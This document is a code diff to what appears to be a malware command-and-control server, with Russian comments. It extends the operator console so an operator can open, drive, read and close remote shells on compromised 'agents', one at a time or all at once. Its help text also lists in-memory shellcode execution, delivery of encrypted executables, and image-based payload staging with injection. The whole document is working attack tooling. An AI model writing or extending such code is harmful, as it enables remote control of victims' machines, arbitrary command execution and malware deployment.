@@ -566,9 +566,16 @@ def beacon():
         c_task(f'tasks  {agent_id[:8]}...  from {ip}  @ {time.strftime("%H:%M:%S")}')
         for t in tasks:
             if 'shell' in t:
-                cmd = t.get('shell', '')
-                if cmd:
-                    print(f'    {C.YELLOW}└─ shell:{C.RESET} {cmd[:60]}')
+                sh = t.get('shell', '')
+                if isinstance(sh, dict):
+                    act = sh.get('action', '?')
+                    dat = sh.get('data', '')
+                    line = f'    {C.YELLOW}└─ shell:{C.RESET} {act}'
+                    if dat:
+                        line += f' {dat[:60]}'
+                    print(line)
+                elif sh:
+                    print(f'    {C.YELLOW}└─ shell:{C.RESET} {sh[:60]}')
                 else:
                     print(f'    {C.YELLOW}└─ shell (no cmd){C.RESET}')
             elif 'shellcode' in t:
@@ -709,29 +716,67 @@ def operator_console():
                 _print_agent_row(a)
 
         elif cmd == 'shell':
+            # старт шелла для всех агентов
             agents = db_agents_list()
             if not agents:
                 c_warn('нет агентов')
                 continue
-            count = 0
             for a in agents:
-                db_task_add(a['id'], {'shell': ''})
-                count += 1
-            c_task(f'Shell-задача (без параметров) поставлена для {count} агент(ов)')
+                db_task_add(a['id'], {'shell': {'action': 'start'}})
+            c_task(f'Shell start поставлен для {len(agents)} агент(ов)')
+
+        elif cmd.startswith('shell start '):
+            aid_arg = cmd.split(' ', 2)[2].strip()
+            aid = find_agent_by_prefix(aid_arg)
+            if not aid:
+                c_err(f'агент не найден: {aid_arg}')
+                continue
+            db_task_add(aid, {'shell': {'action': 'start'}})
+            c_task(f'Shell start поставлен для {aid[:8]}...')
+
+        elif cmd.startswith('shell read '):
+            aid_arg = cmd.split(' ', 2)[2].strip()
+            aid = find_agent_by_prefix(aid_arg)
+            if not aid:
+                c_err(f'агент не найден: {aid_arg}')
+                continue
+            db_task_add(aid, {'shell': {'action': 'read'}})
+            c_task(f'Shell read поставлен для {aid[:8]}...')
+
+        elif cmd.startswith('shell stop '):
+            aid_arg = cmd.split(' ', 2)[2].strip()
+            aid = find_agent_by_prefix(aid_arg)
+            if not aid:
+                c_err(f'агент не найден: {aid_arg}')
+                continue
+            db_task_add(aid, {'shell': {'action': 'stop'}})
+            c_task(f'Shell stop поставлен для {aid[:8]}...')
+
+        elif cmd.startswith('shell exec '):
+            parts = cmd.split(' ', 3)
+            if len(parts) < 4:
+                c_warn('usage: shell exec <id> <command>')
+                continue
+            aid_arg, command = parts[2], parts[3]
+            aid = find_agent_by_prefix(aid_arg)
+            if not aid:
+                c_err(f'агент не найден: {aid_arg}')
+                continue
+            db_task_add(aid, {'shell': {'action': 'exec', 'data': command}})
+            c_task(f'Shell exec поставлен для {aid[:8]}... ({C.YELLOW}{command}{C.RESET})')
 
         elif cmd.startswith('shell '):
+            # shortcut: shell <id> = start
             aid_arg = cmd.split(' ', 1)[1].strip()
             aid = find_agent_by_prefix(aid_arg)
             if not aid:
                 c_err(f'агент не найден: {aid_arg}')
                 continue
-            if not db_agent_exists(aid):
-                c_err(f'неизвестный агент: {aid}')
-                continue
-            db_task_add(aid, {'shell': ''})
-            c_task(f'Shell-задача (без параметров) поставлена для {aid[:8]}...')
+            db_task_add(aid, {'shell': {'action': 'start'}})
+            c_task(f'Shell start поставлен для {aid[:8]}...')
 
         elif cmd.startswith('task '):
+            # alias exec: task <id> <command>
             parts = cmd.split(' ', 2)
             if len(parts) != 3:
                 c_warn('usage: task <id> <command>')
@@ -741,11 +786,8 @@ def operator_console():
             if not aid:
                 c_err(f'агент не найден: {aid_arg}')
                 continue
-            if not db_agent_exists(aid):
-                c_err(f'неизвестный агент: {aid}')
-                continue
-            db_task_add(aid, {'shell': command})
-            c_task(f'Shell-задача поставлена для {aid[:8]}... ({C.YELLOW}{command}{C.RESET})')
+            db_task_add(aid, {'shell': {'action': 'exec', 'data': command}})
+            c_task(f'Shell exec поставлен для {aid[:8]}... ({C.YELLOW}{command}{C.RESET})')
 
         elif cmd.startswith('shellcode '):
             parts = cmd.split(' ', 2)
@@ -1081,9 +1123,12 @@ def operator_console():
   {C.BOLD}{C.WHITE}Основные команды:{C.RESET}
   {C.CYAN}list{C.RESET}                       — список агентов (ID, IP, HOST, USER, ADMIN, VER, AGE)
   {C.CYAN}info <id>{C.RESET}                  — полная инфа по агенту
-  {C.CYAN}shell{C.RESET}                      — shell-задача БЕЗ параметров (всем)
-  {C.CYAN}shell <id>{C.RESET}                 — shell-задача БЕЗ параметров (одному)
-  {C.CYAN}task <id> <cmd>{C.RESET}            — shell-задача С командой
+  {C.CYAN}shell{C.RESET}                      — запустить шелл у всех агентов
+  {C.CYAN}shell start <id>{C.RESET}           — запустить шелл (start)
+  {C.CYAN}shell exec <id> <cmd>{C.RESET}      — выполнить команду в шелле
+  {C.CYAN}shell read <id>{C.RESET}            — прочитать вывод шелла
+  {C.CYAN}shell stop <id>{C.RESET}            — остановить шелл
+  {C.CYAN}task <id> <cmd>{C.RESET}            — алиас shell exec
   {C.CYAN}shellcode <id> <file.bin>{C.RESET}  — выполнить шеллкод в памяти (AES)
   {C.CYAN}exec <id> <file.exe>{C.RESET}       — зашифровать EXE (AES-CBC) и отправить агенту
   {C.CYAN}stage_url <id> <url>{C.RESET}       — отправить URL картинки (клиент скачает и инжектит)
